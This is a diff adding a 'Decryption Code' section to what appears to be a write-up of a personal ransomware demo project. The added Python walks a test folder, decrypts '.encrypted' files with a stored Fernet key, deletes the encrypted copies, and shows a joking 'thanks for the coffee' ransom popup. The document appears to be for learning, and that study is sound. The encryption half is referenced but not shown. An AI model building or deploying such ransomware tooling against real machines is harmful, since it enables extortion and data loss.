@@ -78,5 +78,57 @@ sys.exit()
 # https://www.geeksforgeeks.org/encrypt-and-decrypt-files-using-python/
 # https://stackoverflow.com/questions/73088119/how-would-i-encrypt-a-list-of-files-in-python-using-fernet
 ```
+## Decryption Code
+```
+from cryptography.fernet import Fernet
+import os
+import tkinter as tk
+from tkinter import messagebox
+import sys
 
+# Function to Decrypt Files
+def decrypt_file(encrypted_file_path, key):
+    fernet = Fernet(key)
+    with open(encrypted_file_path, 'rb') as encrypted_file:
+        encrypted_data = encrypted_file.read()
+        decrypted_data = fernet.decrypt(encrypted_data)
+    decrypted_file_path = encrypted_file_path[:-len('.encrypted')]
+    with open(decrypted_file_path, 'wb') as decrypted_file:
+        decrypted_file.write(decrypted_data)
+    return decrypted_file_path  # Return the path of the decrypted file
+
+def decrypt_files_in_folder(folder_path, key):
+    for root, dirs, files in os.walk(folder_path):
+        for file in files:
+            if file.endswith('.encrypted'):
+                encrypted_file_path = os.path.join(root, file)
+                decrypted_file_path = decrypt_file(encrypted_file_path, key)
+
+                # Remove the encrypted file after decryption
+                os.remove(encrypted_file_path)
+                print(f"Encrypted file '{encrypted_file_path}' has been decrypted and removed.")
+
+# Popup Message ("You got hit by ransomware!") or something
+def show_popup(message):
+    root = tk.Tk()
+    root.withdraw()  # Hide the main window
+
+    messagebox.showinfo("Important Message", message)
+
+    root.mainloop()
+
+if __name__ == "__main__":
+    key_file_path = 'filekey.key'
+    with open(key_file_path, 'rb') as key_file:
+        key = key_file.read()
+
+    folder_to_decrypt = "C:\\Users\\micah\\Desktop\\EncryptMe"
+    decrypt_files_in_folder(folder_to_decrypt, key)
+
+# Ransomware Popup
+message_text = "Your files are decrypted! Thanks for the coffee <3"
+show_popup(message_text)
+
+sys.exit()
+```
 ## Defender
